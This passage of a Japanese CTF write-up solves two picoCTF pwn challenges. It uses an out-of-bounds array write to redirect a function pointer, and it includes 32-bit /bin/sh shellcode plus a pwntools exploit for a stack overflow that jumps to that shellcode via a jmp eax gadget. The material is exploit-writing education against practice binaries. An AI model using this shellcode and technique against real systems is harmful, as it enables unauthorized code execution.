+<h3 id="function-overwritepwn">function overwrite(Pwn)</h3>
+<blockquote>
+<h4 id="description-3">Description</h4>
+<p>Story telling class 2/2</p>
+</blockquote>
+<p>あんまりDescriptionになっていないDescriptionですが、以下のような問題コードが与えられました。</p>
+<pre class="astro-code" data-language="c" tabindex="0"><code class="language-c"><span style="color:var(--astro-code-token-keyword)">#include</span> <span style="color:var(--astro-code-token-string-expression)">&lt;stdio.h&gt;</span>
+<span style="color:var(--astro-code-token-keyword)">#include</span> <span style="color:var(--astro-code-token-string-expression)">&lt;stdlib.h&gt;</span>
+<span style="color:var(--astro-code-token-keyword)">#include</span> <span style="color:var(--astro-code-token-string-expression)">&lt;string.h&gt;</span>
+<span style="color:var(--astro-code-token-keyword)">#include</span> <span style="color:var(--astro-code-token-string-expression)">&lt;unistd.h&gt;</span>
+<span style="color:var(--astro-code-token-keyword)">#include</span> <span style="color:var(--astro-code-token-string-expression)">&lt;sys/types.h&gt;</span>
+<span style="color:var(--astro-code-token-keyword)">#include</span> <span style="color:var(--astro-code-token-string-expression)">&lt;wchar.h&gt;</span>
+<span style="color:var(--astro-code-token-keyword)">#include</span> <span style="color:var(--astro-code-token-string-expression)">&lt;locale.h&gt;</span>
+
+<span style="color:var(--astro-code-token-keyword)">#define</span> <span style="color:var(--astro-code-token-function)">BUFSIZE</span> <span style="color:var(--astro-code-token-constant)">64</span>
+<span style="color:var(--astro-code-token-keyword)">#define</span> <span style="color:var(--astro-code-token-function)">FLAGSIZE</span> <span style="color:var(--astro-code-token-constant)">64</span>
+
+<span style="color:var(--astro-code-token-keyword)">int</span> <span style="color:var(--astro-code-token-function)">calculate_story_score</span>(<span style="color:var(--astro-code-token-keyword)">char</span> <span style="color:var(--astro-code-token-keyword)">*</span>story<span style="color:var(--astro-code-token-punctuation)">,</span> <span style="color:var(--astro-code-token-keyword)">size_t</span> len)
+{
+  <span style="color:var(--astro-code-token-keyword)">int</span> score <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-constant)">0</span>;
+  <span style="color:var(--astro-code-token-keyword)">for</span> (<span style="color:var(--astro-code-token-keyword)">size_t</span> i <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-constant)">0</span>; i <span style="color:var(--astro-code-token-keyword)">&lt;</span> len; i<span style="color:var(--astro-code-token-keyword)">++</span>)
+  {
+    score <span style="color:var(--astro-code-token-keyword)">+=</span> story[i];
+  }
+
+  <span style="color:var(--astro-code-token-keyword)">return</span> score;
+}
+
+<span style="color:var(--astro-code-token-keyword)">void</span> <span style="color:var(--astro-code-token-function)">easy_checker</span>(<span style="color:var(--astro-code-token-keyword)">char</span> <span style="color:var(--astro-code-token-keyword)">*</span>story<span style="color:var(--astro-code-token-punctuation)">,</span> <span style="color:var(--astro-code-token-keyword)">size_t</span> len)
+{
+  <span style="color:var(--astro-code-token-keyword)">if</span> (<span style="color:var(--astro-code-token-function)">calculate_story_score(story</span><span style="color:var(--astro-code-token-punctuation)">,</span><span style="color:var(--astro-code-token-function)"> len)</span> <span style="color:var(--astro-code-token-keyword)">==</span> <span style="color:var(--astro-code-token-constant)">1337</span>)
+  {
+    <span style="color:var(--astro-code-token-keyword)">char</span> buf[FLAGSIZE] <span style="color:var(--astro-code-token-keyword)">=</span> {<span style="color:var(--astro-code-token-constant)">0</span>};
+    FILE <span style="color:var(--astro-code-token-keyword)">*</span>f <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-function)">fopen(</span><span style="color:var(--astro-code-token-string-expression)">"flag.txt"</span><span style="color:var(--astro-code-token-punctuation)">,</span><span style="color:var(--astro-code-token-function)"> </span><span style="color:var(--astro-code-token-string-expression)">"r"</span><span style="color:var(--astro-code-token-function)">)</span>;
+    <span style="color:var(--astro-code-token-keyword)">if</span> (f <span style="color:var(--astro-code-token-keyword)">==</span> <span style="color:var(--astro-code-token-constant)">NULL</span>)
+    {
+      <span style="color:var(--astro-code-token-function)">printf(</span><span style="color:var(--astro-code-token-string-expression)">"</span><span style="color:var(--astro-code-token-constant)">%s</span><span style="color:var(--astro-code-token-string-expression)"> </span><span style="color:var(--astro-code-token-constant)">%s</span><span style="color:var(--astro-code-token-string-expression)">"</span><span style="color:var(--astro-code-token-punctuation)">,</span><span style="color:var(--astro-code-token-function)"> </span><span style="color:var(--astro-code-token-string-expression)">"Please create 'flag.txt' in this directory with your"</span><span style="color:var(--astro-code-token-punctuation)">,</span>
+<span style="color:var(--astro-code-token-function)">                      </span><span style="color:var(--astro-code-token-string-expression)">"own debugging flag.\n"</span><span style="color:var(--astro-code-token-function)">)</span>;
+      <span style="color:var(--astro-code-token-function)">exit(</span><span style="color:var(--astro-code-token-constant)">0</span><span style="color:var(--astro-code-token-function)">)</span>;
+    }
+
+    <span style="color:var(--astro-code-token-function)">fgets(buf</span><span style="color:var(--astro-code-token-punctuation)">,</span><span style="color:var(--astro-code-token-function)"> FLAGSIZE</span><span style="color:var(--astro-code-token-punctuation)">,</span><span style="color:var(--astro-code-token-function)"> f)</span>;<span style="color:var(--astro-code-token-comment)"> // size bound read</span>
+    <span style="color:var(--astro-code-token-function)">printf(</span><span style="color:var(--astro-code-token-string-expression)">"You're 1337. Here's the flag.\n"</span><span style="color:var(--astro-code-token-function)">)</span>;
+    <span style="color:var(--astro-code-token-function)">printf(</span><span style="color:var(--astro-code-token-string-expression)">"</span><span style="color:var(--astro-code-token-constant)">%s</span><span style="color:var(--astro-code-token-string-expression)">\n"</span><span style="color:var(--astro-code-token-punctuation)">,</span><span style="color:var(--astro-code-token-function)"> buf)</span>;
+  }
+  <span style="color:var(--astro-code-token-keyword)">else</span>
+  {
+    <span style="color:var(--astro-code-token-function)">printf(</span><span style="color:var(--astro-code-token-string-expression)">"You've failed this class."</span><span style="color:var(--astro-code-token-function)">)</span>;
+  }
+}
+
+<span style="color:var(--astro-code-token-keyword)">void</span> <span style="color:var(--astro-code-token-function)">hard_checker</span>(<span style="color:var(--astro-code-token-keyword)">char</span> <span style="color:var(--astro-code-token-keyword)">*</span>story<span style="color:var(--astro-code-token-punctuation)">,</span> <span style="color:var(--astro-code-token-keyword)">size_t</span> len)
+{
+  <span style="color:var(--astro-code-token-keyword)">if</span> (<span style="color:var(--astro-code-token-function)">calculate_story_score(story</span><span style="color:var(--astro-code-token-punctuation)">,</span><span style="color:var(--astro-code-token-function)"> len)</span> <span style="color:var(--astro-code-token-keyword)">==</span> <span style="color:var(--astro-code-token-constant)">13371337</span>)
+  {
+    <span style="color:var(--astro-code-token-keyword)">char</span> buf[FLAGSIZE] <span style="color:var(--astro-code-token-keyword)">=</span> {<span style="color:var(--astro-code-token-constant)">0</span>};
+    FILE <span style="color:var(--astro-code-token-keyword)">*</span>f <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-function)">fopen(</span><span style="color:var(--astro-code-token-string-expression)">"flag.txt"</span><span style="color:var(--astro-code-token-punctuation)">,</span><span style="color:var(--astro-code-token-function)"> </span><span style="color:var(--astro-code-token-string-expression)">"r"</span><span style="color:var(--astro-code-token-function)">)</span>;
+    <span style="color:var(--astro-code-token-keyword)">if</span> (f <span style="color:var(--astro-code-token-keyword)">==</span> <span style="color:var(--astro-code-token-constant)">NULL</span>)
+    {
+      <span style="color:var(--astro-code-token-function)">printf(</span><span style="color:var(--astro-code-token-string-expression)">"</span><span style="color:var(--astro-code-token-constant)">%s</span><span style="color:var(--astro-code-token-string-expression)"> </span><span style="color:var(--astro-code-token-constant)">%s</span><span style="color:var(--astro-code-token-string-expression)">"</span><span style="color:var(--astro-code-token-punctuation)">,</span><span style="color:var(--astro-code-token-function)"> </span><span style="color:var(--astro-code-token-string-expression)">"Please create 'flag.txt' in this directory with your"</span><span style="color:var(--astro-code-token-punctuation)">,</span>
+<span style="color:var(--astro-code-token-function)">                      </span><span style="color:var(--astro-code-token-string-expression)">"own debugging flag.\n"</span><span style="color:var(--astro-code-token-function)">)</span>;
+      <span style="color:var(--astro-code-token-function)">exit(</span><span style="color:var(--astro-code-token-constant)">0</span><span style="color:var(--astro-code-token-function)">)</span>;
+    }
+
+    <span style="color:var(--astro-code-token-function)">fgets(buf</span><span style="color:var(--astro-code-token-punctuation)">,</span><span style="color:var(--astro-code-token-function)"> FLAGSIZE</span><span style="color:var(--astro-code-token-punctuation)">,</span><span style="color:var(--astro-code-token-function)"> f)</span>;<span style="color:var(--astro-code-token-comment)"> // size bound read</span>
+    <span style="color:var(--astro-code-token-function)">printf(</span><span style="color:var(--astro-code-token-string-expression)">"You're 13371337. Here's the flag.\n"</span><span style="color:var(--astro-code-token-function)">)</span>;
+    <span style="color:var(--astro-code-token-function)">printf(</span><span style="color:var(--astro-code-token-string-expression)">"</span><span style="color:var(--astro-code-token-constant)">%s</span><span style="color:var(--astro-code-token-string-expression)">\n"</span><span style="color:var(--astro-code-token-punctuation)">,</span><span style="color:var(--astro-code-token-function)"> buf)</span>;
+  }
+  <span style="color:var(--astro-code-token-keyword)">else</span>
+  {
+    <span style="color:var(--astro-code-token-function)">printf(</span><span style="color:var(--astro-code-token-string-expression)">"You've failed this class."</span><span style="color:var(--astro-code-token-function)">)</span>;
+  }
+}
+
+<span style="color:var(--astro-code-token-keyword)">void</span> (<span style="color:var(--astro-code-token-keyword)">*</span>check)(<span style="color:var(--astro-code-token-keyword)">char*</span><span style="color:var(--astro-code-token-punctuation)">,</span> <span style="color:var(--astro-code-token-keyword)">size_t</span>) <span style="color:var(--astro-code-token-keyword)">=</span> hard_checker;
+<span style="color:var(--astro-code-token-keyword)">int</span> fun[<span style="color:var(--astro-code-token-constant)">10</span>] <span style="color:var(--astro-code-token-keyword)">=</span> {<span style="color:var(--astro-code-token-constant)">0</span>};
+
+<span style="color:var(--astro-code-token-keyword)">void</span> <span style="color:var(--astro-code-token-function)">vuln</span>()
+{
+  <span style="color:var(--astro-code-token-keyword)">char</span> story[<span style="color:var(--astro-code-token-constant)">128</span>];
+  <span style="color:var(--astro-code-token-keyword)">int</span> num1<span style="color:var(--astro-code-token-punctuation)">,</span> num2;
+
+  <span style="color:var(--astro-code-token-function)">printf(</span><span style="color:var(--astro-code-token-string-expression)">"Tell me a story and then I'll tell you if you're a 1337 &gt;&gt; "</span><span style="color:var(--astro-code-token-function)">)</span>;
+  <span style="color:var(--astro-code-token-function)">scanf(</span><span style="color:var(--astro-code-token-string-expression)">"</span><span style="color:var(--astro-code-token-constant)">%127s</span><span style="color:var(--astro-code-token-string-expression)">"</span><span style="color:var(--astro-code-token-punctuation)">,</span><span style="color:var(--astro-code-token-function)"> story)</span>;
+  <span style="color:var(--astro-code-token-function)">printf(</span><span style="color:var(--astro-code-token-string-expression)">"On a totally unrelated note, give me two numbers. Keep the first one less than 10.\n"</span><span style="color:var(--astro-code-token-function)">)</span>;
+  <span style="color:var(--astro-code-token-function)">scanf(</span><span style="color:var(--astro-code-token-string-expression)">"</span><span style="color:var(--astro-code-token-constant)">%d</span><span style="color:var(--astro-code-token-string-expression)"> </span><span style="color:var(--astro-code-token-constant)">%d</span><span style="color:var(--astro-code-token-string-expression)">"</span><span style="color:var(--astro-code-token-punctuation)">,</span><span style="color:var(--astro-code-token-function)"> </span><span style="color:var(--astro-code-token-keyword)">&amp;</span><span style="color:var(--astro-code-token-function)">num1</span><span style="color:var(--astro-code-token-punctuation)">,</span><span style="color:var(--astro-code-token-function)"> </span><span style="color:var(--astro-code-token-keyword)">&amp;</span><span style="color:var(--astro-code-token-function)">num2)</span>;
+
+  <span style="color:var(--astro-code-token-keyword)">if</span> (num1 <span style="color:var(--astro-code-token-keyword)">&lt;</span> <span style="color:var(--astro-code-token-constant)">10</span>)
+  {
+    fun[num1] <span style="color:var(--astro-code-token-keyword)">+=</span> num2;
+  }
+
+  <span style="color:var(--astro-code-token-function)">check(story</span><span style="color:var(--astro-code-token-punctuation)">,</span><span style="color:var(--astro-code-token-function)"> strlen(story))</span>;
+}
+ 
+<span style="color:var(--astro-code-token-keyword)">int</span> <span style="color:var(--astro-code-token-function)">main</span>(<span style="color:var(--astro-code-token-keyword)">int</span> argc<span style="color:var(--astro-code-token-punctuation)">,</span> <span style="color:var(--astro-code-token-keyword)">char</span> <span style="color:var(--astro-code-token-keyword)">**</span>argv)
+{
+
+  <span style="color:var(--astro-code-token-function)">setvbuf(stdout</span><span style="color:var(--astro-code-token-punctuation)">,</span><span style="color:var(--astro-code-token-function)"> </span><span style="color:var(--astro-code-token-constant)">NULL</span><span style="color:var(--astro-code-token-punctuation)">,</span><span style="color:var(--astro-code-token-function)"> _IONBF</span><span style="color:var(--astro-code-token-punctuation)">,</span><span style="color:var(--astro-code-token-function)"> </span><span style="color:var(--astro-code-token-constant)">0</span><span style="color:var(--astro-code-token-function)">)</span>;
+
+  <span style="color:var(--astro-code-token-comment)">// Set the gid to the effective gid</span>
+  <span style="color:var(--astro-code-token-comment)">// this prevents /bin/sh from dropping the privileges</span>
+  <span style="color:var(--astro-code-token-keyword)">gid_t</span> gid <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-function)">getegid()</span>;
+  <span style="color:var(--astro-code-token-function)">setresgid(gid</span><span style="color:var(--astro-code-token-punctuation)">,</span><span style="color:var(--astro-code-token-function)"> gid</span><span style="color:var(--astro-code-token-punctuation)">,</span><span style="color:var(--astro-code-token-function)"> gid)</span>;
+  <span style="color:var(--astro-code-token-function)">vuln()</span>;
+  <span style="color:var(--astro-code-token-keyword)">return</span> <span style="color:var(--astro-code-token-constant)">0</span>;
+}
+</code></pre>
+<p>普通に実行すると<code>vuln</code>が<code>check</code>という関数呼び出します。</p>
+<p>この<code>check</code>関数は、<code>void (*check)(char*, size_t) = hard_checker;</code>の通り<code>hard_checker</code>関数のポインタが格納されているようです。</p>
+<p>Flag取得までの大まかな流れとしては、この関数アドレスを<code>easy_checker</code>関数のアドレスに書き換えた上で<code>calculate_story_score(story, len) == 1337</code>を満たす入力値を特定する感じでした。</p>
+<p>ここで、関数アドレスの書き換えですが、直接的にアドレスを書き換えるのではなく、以下のコードを悪用して相対アドレスの書き換えを行いました。</p>
+<pre class="astro-code" data-language="c" tabindex="0"><code class="language-c"><span style="color:var(--astro-code-token-keyword)">if</span> (num1 <span style="color:var(--astro-code-token-keyword)">&lt;</span> <span style="color:var(--astro-code-token-constant)">10</span>)
+{
+    fun[num1] <span style="color:var(--astro-code-token-keyword)">+=</span> num2;
+}
+</code></pre>
+<p>具体的には、2回目の入力を<code>-16 -314</code>にすることで、配列<code>fun</code>の先頭アドレスから-16バイトしたアドレスの値を-314させることができます。</p>
+<p>これによって、元々<code>hard_checker</code>関数のアドレスが格納されていた変数<code>check</code>の値が、<code>hard_checker</code>関数のアドレス-314に上書きされ、<code>easy_checker</code>関数のアドレスを指すようになります。</p>
+<p>ここで、127文字以内の入力で以下の計算結果が1337になる値を求めた結果、1回目の入力は<code>aaaaaaaaaaaaaL</code>となり、Flagを取得することができました。</p>
+<pre class="astro-code" data-language="c" tabindex="0"><code class="language-c"><span style="color:var(--astro-code-token-keyword)">int</span> <span style="color:var(--astro-code-token-function)">calculate_story_score</span>(<span style="color:var(--astro-code-token-keyword)">char</span> <span style="color:var(--astro-code-token-keyword)">*</span>story<span style="color:var(--astro-code-token-punctuation)">,</span> <span style="color:var(--astro-code-token-keyword)">size_t</span> len)
+{
+  <span style="color:var(--astro-code-token-keyword)">int</span> score <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-constant)">0</span>;
+  <span style="color:var(--astro-code-token-keyword)">for</span> (<span style="color:var(--astro-code-token-keyword)">size_t</span> i <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-constant)">0</span>; i <span style="color:var(--astro-code-token-keyword)">&lt;</span> len; i<span style="color:var(--astro-code-token-keyword)">++</span>)
+  {
+    score <span style="color:var(--astro-code-token-keyword)">+=</span> story[i];
+  }
+
+  <span style="color:var(--astro-code-token-keyword)">return</span> score;
+}
+</code></pre>
+<h3 id="ropfupwn">ropfu(Pwn)</h3>
+<blockquote>
+<h4 id="description-4">Description</h4>
+<p>What's ROP?</p>
+</blockquote>
+<p>ROPの入門的な問題でした。</p>
+<p>とりあえず<code>objdump</code>を叩いて見ると、スタック領域に実行権限が付与されていることがわかります。</p>
+<pre class="astro-code" data-language="bash" tabindex="0"><code class="language-bash"><span style="color:var(--astro-code-token-function)">$</span> <span style="color:var(--astro-code-token-string)">objdump</span> <span style="color:var(--astro-code-token-string)">-x</span> <span style="color:var(--astro-code-token-string)">vuln</span>
+<span style="color:var(--astro-code-token-function)">vuln:</span>     <span style="color:var(--astro-code-token-string)">file</span> <span style="color:var(--astro-code-token-string)">format</span> <span style="color:var(--astro-code-token-string)">elf32-i386</span>
+<span style="color:var(--astro-code-token-function)">vuln</span>
+<span style="color:var(--astro-code-token-function)">architecture:</span> <span style="color:var(--astro-code-token-string)">i386,</span> <span style="color:var(--astro-code-token-string)">flags</span> <span style="color:var(--astro-code-token-string)">0x00000112:</span>
+<span style="color:var(--astro-code-token-function)">EXEC_P,</span> <span style="color:var(--astro-code-token-string)">HAS_SYMS,</span> <span style="color:var(--astro-code-token-string)">D_PAGED</span>
+<span style="color:var(--astro-code-token-function)">start</span> <span style="color:var(--astro-code-token-string)">address</span> <span style="color:var(--astro-code-token-constant)">0x08049c20</span>
+
+<span style="color:var(--astro-code-token-function)">Program</span> <span style="color:var(--astro-code-token-string)">Header:</span>
+    <span style="color:var(--astro-code-token-function)">LOAD</span> <span style="color:var(--astro-code-token-string)">off</span>    <span style="color:var(--astro-code-token-constant)">0x00000000</span> <span style="color:var(--astro-code-token-string)">vaddr</span> <span style="color:var(--astro-code-token-constant)">0x08048000</span> <span style="color:var(--astro-code-token-string)">paddr</span> <span style="color:var(--astro-code-token-constant)">0x08048000</span> <span style="color:var(--astro-code-token-string)">align</span> <span style="color:var(--astro-code-token-string)">2**12</span>
+         <span style="color:var(--astro-code-token-function)">filesz</span> <span style="color:var(--astro-code-token-constant)">0x000001e8</span> <span style="color:var(--astro-code-token-string)">memsz</span> <span style="color:var(--astro-code-token-constant)">0x000001e8</span> <span style="color:var(--astro-code-token-string)">flags</span> <span style="color:var(--astro-code-token-string)">r--</span>
+    <span style="color:var(--astro-code-token-function)">LOAD</span> <span style="color:var(--astro-code-token-string)">off</span>    <span style="color:var(--astro-code-token-constant)">0x00001000</span> <span style="color:var(--astro-code-token-string)">vaddr</span> <span style="color:var(--astro-code-token-constant)">0x08049000</span> <span style="color:var(--astro-code-token-string)">paddr</span> <span style="color:var(--astro-code-token-constant)">0x08049000</span> <span style="color:var(--astro-code-token-string)">align</span> <span style="color:var(--astro-code-token-string)">2**12</span>
+         <span style="color:var(--astro-code-token-function)">filesz</span> <span style="color:var(--astro-code-token-constant)">0x0006a960</span> <span style="color:var(--astro-code-token-string)">memsz</span> <span style="color:var(--astro-code-token-constant)">0x0006a960</span> <span style="color:var(--astro-code-token-string)">flags</span> <span style="color:var(--astro-code-token-string)">r-x</span>
+    <span style="color:var(--astro-code-token-function)">LOAD</span> <span style="color:var(--astro-code-token-string)">off</span>    <span style="color:var(--astro-code-token-constant)">0x0006c000</span> <span style="color:var(--astro-code-token-string)">vaddr</span> <span style="color:var(--astro-code-token-constant)">0x080b4000</span> <span style="color:var(--astro-code-token-string)">paddr</span> <span style="color:var(--astro-code-token-constant)">0x080b4000</span> <span style="color:var(--astro-code-token-string)">align</span> <span style="color:var(--astro-code-token-string)">2**12</span>
+         <span style="color:var(--astro-code-token-function)">filesz</span> <span style="color:var(--astro-code-token-constant)">0x0002e42d</span> <span style="color:var(--astro-code-token-string)">memsz</span> <span style="color:var(--astro-code-token-constant)">0x0002e42d</span> <span style="color:var(--astro-code-token-string)">flags</span> <span style="color:var(--astro-code-token-string)">r--</span>
+    <span style="color:var(--astro-code-token-function)">LOAD</span> <span style="color:var(--astro-code-token-string)">off</span>    <span style="color:var(--astro-code-token-constant)">0x0009a6a0</span> <span style="color:var(--astro-code-token-string)">vaddr</span> <span style="color:var(--astro-code-token-constant)">0x080e36a0</span> <span style="color:var(--astro-code-token-string)">paddr</span> <span style="color:var(--astro-code-token-constant)">0x080e36a0</span> <span style="color:var(--astro-code-token-string)">align</span> <span style="color:var(--astro-code-token-string)">2**12</span>
+         <span style="color:var(--astro-code-token-function)">filesz</span> <span style="color:var(--astro-code-token-constant)">0x00002c18</span> <span style="color:var(--astro-code-token-string)">memsz</span> <span style="color:var(--astro-code-token-constant)">0x00003950</span> <span style="color:var(--astro-code-token-string)">flags</span> <span style="color:var(--astro-code-token-string)">rw-</span>
+    <span style="color:var(--astro-code-token-function)">NOTE</span> <span style="color:var(--astro-code-token-string)">off</span>    <span style="color:var(--astro-code-token-constant)">0x00000134</span> <span style="color:var(--astro-code-token-string)">vaddr</span> <span style="color:var(--astro-code-token-constant)">0x08048134</span> <span style="color:var(--astro-code-token-string)">paddr</span> <span style="color:var(--astro-code-token-constant)">0x08048134</span> <span style="color:var(--astro-code-token-string)">align</span> <span style="color:var(--astro-code-token-string)">2**2</span>
+         <span style="color:var(--astro-code-token-function)">filesz</span> <span style="color:var(--astro-code-token-constant)">0x00000044</span> <span style="color:var(--astro-code-token-string)">memsz</span> <span style="color:var(--astro-code-token-constant)">0x00000044</span> <span style="color:var(--astro-code-token-string)">flags</span> <span style="color:var(--astro-code-token-string)">r--</span>
+     <span style="color:var(--astro-code-token-function)">TLS</span> <span style="color:var(--astro-code-token-string)">off</span>    <span style="color:var(--astro-code-token-constant)">0x0009a6a0</span> <span style="color:var(--astro-code-token-string)">vaddr</span> <span style="color:var(--astro-code-token-constant)">0x080e36a0</span> <span style="color:var(--astro-code-token-string)">paddr</span> <span style="color:var(--astro-code-token-constant)">0x080e36a0</span> <span style="color:var(--astro-code-token-string)">align</span> <span style="color:var(--astro-code-token-string)">2**2</span>
+         <span style="color:var(--astro-code-token-function)">filesz</span> <span style="color:var(--astro-code-token-constant)">0x00000010</span> <span style="color:var(--astro-code-token-string)">memsz</span> <span style="color:var(--astro-code-token-constant)">0x00000030</span> <span style="color:var(--astro-code-token-string)">flags</span> <span style="color:var(--astro-code-token-string)">r--</span>
+   <span style="color:var(--astro-code-token-function)">STACK</span> <span style="color:var(--astro-code-token-string)">off</span>    <span style="color:var(--astro-code-token-constant)">0x00000000</span> <span style="color:var(--astro-code-token-string)">vaddr</span> <span style="color:var(--astro-code-token-constant)">0x00000000</span> <span style="color:var(--astro-code-token-string)">paddr</span> <span style="color:var(--astro-code-token-constant)">0x00000000</span> <span style="color:var(--astro-code-token-string)">align</span> <span style="color:var(--astro-code-token-string)">2**4</span>
+         <span style="color:var(--astro-code-token-function)">filesz</span> <span style="color:var(--astro-code-token-constant)">0x00000000</span> <span style="color:var(--astro-code-token-string)">memsz</span> <span style="color:var(--astro-code-token-constant)">0x00000000</span> <span style="color:var(--astro-code-token-string)">flags</span> <span style="color:var(--astro-code-token-string)">rwx</span>
+   <span style="color:var(--astro-code-token-function)">RELRO</span> <span style="color:var(--astro-code-token-string)">off</span>    <span style="color:var(--astro-code-token-constant)">0x0009a6a0</span> <span style="color:var(--astro-code-token-string)">vaddr</span> <span style="color:var(--astro-code-token-constant)">0x080e36a0</span> <span style="color:var(--astro-code-token-string)">paddr</span> <span style="color:var(--astro-code-token-constant)">0x080e36a0</span> <span style="color:var(--astro-code-token-string)">align</span> <span style="color:var(--astro-code-token-string)">2**0</span>
+         <span style="color:var(--astro-code-token-function)">filesz</span> <span style="color:var(--astro-code-token-constant)">0x00001960</span> <span style="color:var(--astro-code-token-string)">memsz</span> <span style="color:var(--astro-code-token-constant)">0x00001960</span> <span style="color:var(--astro-code-token-string)">flags</span> <span style="color:var(--astro-code-token-string)">r--</span>
+</code></pre>
+<p>BOFを使って書き換えられるスタック領域のバイトサイズは28バイトでしたので、この範囲に収まるようにシェルを取得するシェルコードを作成します。</p>
+<p>シェルコードは以下のアセンブリで作成できました。</p>
+<pre class="astro-code" data-language="c" tabindex="0"><code class="language-c">; binsh2.s
+BITS <span style="color:var(--astro-code-token-constant)">32</span>
+global _start
+ 
+_start:
+    mov eax<span style="color:var(--astro-code-token-punctuation)">,</span> <span style="color:var(--astro-code-token-constant)">11</span>
+    jmp buf
+setebx:
+    pop ebx
+    xor ecx<span style="color:var(--astro-code-token-punctuation)">,</span> ecx
+    xor edx<span style="color:var(--astro-code-token-punctuation)">,</span> edx
+    <span style="color:var(--astro-code-token-keyword)">int</span> <span style="color:var(--astro-code-token-keyword)">0x</span><span style="color:var(--astro-code-token-constant)">80</span>
+buf:
+    call setebx
+    db <span style="color:var(--astro-code-token-string-expression)">'/bin/sh'</span><span style="color:var(--astro-code-token-punctuation)">,</span> <span style="color:var(--astro-code-token-constant)">0</span>
+</code></pre>
+<p>x86CPUでexecveを呼び出しています。</p>
+<p>詳しくは以下。</p>
+<p>参考：<a href="https://inaz2.hatenablog.com/entry/2014/03/13/013056">Linux x86用のシェルコードを書いてみる - ももいろテクノロジー</a></p>
+<p>参考：<a href="https://book.mynavi.jp/manatee/detail/id=64562">シェルコードとは｜Tech Book Zone Manatee</a></p>
+<p>このシェルコードをスタックに埋め込んだ後、リターンアドレスに<code>ret rsp</code>のガジェットを入れてあげればOK、と思ったのですがそのようなガジェットが見つかりませんでした。</p>
+<p>そこで、<code>jmp eax</code>のガジェットを探してそのアドレスを入れてあげることでFlagが取得できました。</p>
+<p>最終的なSolverは以下です。</p>
+<pre class="astro-code" data-language="python" tabindex="0"><code class="language-python"><span style="color:var(--astro-code-token-keyword)">from</span> pwn <span style="color:var(--astro-code-token-keyword)">import</span> <span style="color:var(--astro-code-token-keyword)">*</span>
+<span style="color:var(--astro-code-token-keyword)">import</span> binascii
+<span style="color:var(--astro-code-token-keyword)">import</span> time
+
+elf <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-function)">ELF</span><span style="color:var(--astro-code-token-punctuation)">(</span><span style="color:var(--astro-code-token-string-expression)">"./vuln"</span><span style="color:var(--astro-code-token-punctuation)">)</span>
+context<span style="color:var(--astro-code-token-punctuation)">.</span>binary <span style="color:var(--astro-code-token-keyword)">=</span> elf
+
+<span style="color:var(--astro-code-token-keyword)">with</span> <span style="color:var(--astro-code-token-function)">open</span><span style="color:var(--astro-code-token-punctuation)">(</span><span style="color:var(--astro-code-token-string-expression)">"shellcode"</span><span style="color:var(--astro-code-token-punctuation)">, </span><span style="color:var(--astro-code-token-string-expression)">"rb"</span><span style="color:var(--astro-code-token-punctuation)">)</span> <span style="color:var(--astro-code-token-keyword)">as</span> f<span style="color:var(--astro-code-token-punctuation)">:</span>
+    payload <span style="color:var(--astro-code-token-keyword)">=</span> f<span style="color:var(--astro-code-token-punctuation)">.</span><span style="color:var(--astro-code-token-function)">read</span><span style="color:var(--astro-code-token-punctuation)">()</span>
+
+<span style="color:var(--astro-code-token-function)">print</span><span style="color:var(--astro-code-token-punctuation)">(</span><span style="color:var(--astro-code-token-function)">len</span><span style="color:var(--astro-code-token-punctuation)">(payload))</span>
+payload <span style="color:var(--astro-code-token-keyword)">+=</span> <span style="color:var(--astro-code-token-keyword)">b</span><span style="color:var(--astro-code-token-string-expression)">"\x90"</span><span style="color:var(--astro-code-token-keyword)">*</span>(<span style="color:var(--astro-code-token-constant)">28</span><span style="color:var(--astro-code-token-keyword)">-</span><span style="color:var(--astro-code-token-function)">len</span><span style="color:var(--astro-code-token-punctuation)">(payload)</span>)
+ret <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-function)">p32</span><span style="color:var(--astro-code-token-punctuation)">(</span><span style="color:var(--astro-code-token-keyword)">0x</span><span style="color:var(--astro-code-token-constant)">0805334b</span><span style="color:var(--astro-code-token-punctuation)">)</span> <span style="color:var(--astro-code-token-comment)"># jmp eax</span>
+payload <span style="color:var(--astro-code-token-keyword)">+=</span> ret
+
+<span style="color:var(--astro-code-token-keyword)">with</span> <span style="color:var(--astro-code-token-function)">open</span><span style="color:var(--astro-code-token-punctuation)">(</span><span style="color:var(--astro-code-token-string-expression)">"shellcode"</span><span style="color:var(--astro-code-token-punctuation)">, </span><span style="color:var(--astro-code-token-string-expression)">"wb"</span><span style="color:var(--astro-code-token-punctuation)">)</span> <span style="color:var(--astro-code-token-keyword)">as</span> f<span style="color:var(--astro-code-token-punctuation)">:</span>
+    f<span style="color:var(--astro-code-token-punctuation)">.</span><span style="color:var(--astro-code-token-function)">write</span><span style="color:var(--astro-code-token-punctuation)">(payload)</span>
+
+<span style="color:var(--astro-code-token-comment)"># Local</span>
+p <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-function)">process</span><span style="color:var(--astro-code-token-punctuation)">(</span><span style="color:var(--astro-code-token-string-expression)">"./vuln"</span><span style="color:var(--astro-code-token-punctuation)">)</span>
+
+<span style="color:var(--astro-code-token-comment)"># Remote</span>
+p <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-function)">remote</span><span style="color:var(--astro-code-token-punctuation)">(</span><span style="color:var(--astro-code-token-string-expression)">"saturn.picoctf.net"</span><span style="color:var(--astro-code-token-punctuation)">, </span><span style="color:var(--astro-code-token-constant)">59222</span><span style="color:var(--astro-code-token-punctuation)">)</span>
+
+r <span style="color:var(--astro-code-token-keyword)">=</span> p<span style="color:var(--astro-code-token-punctuation)">.</span><span style="color:var(--astro-code-token-function)">recvline</span><span style="color:var(--astro-code-token-punctuation)">()</span>
+p<span style="color:var(--astro-code-token-punctuation)">.</span><span style="color:var(--astro-code-token-function)">sendline</span><span style="color:var(--astro-code-token-punctuation)">(payload)</span>
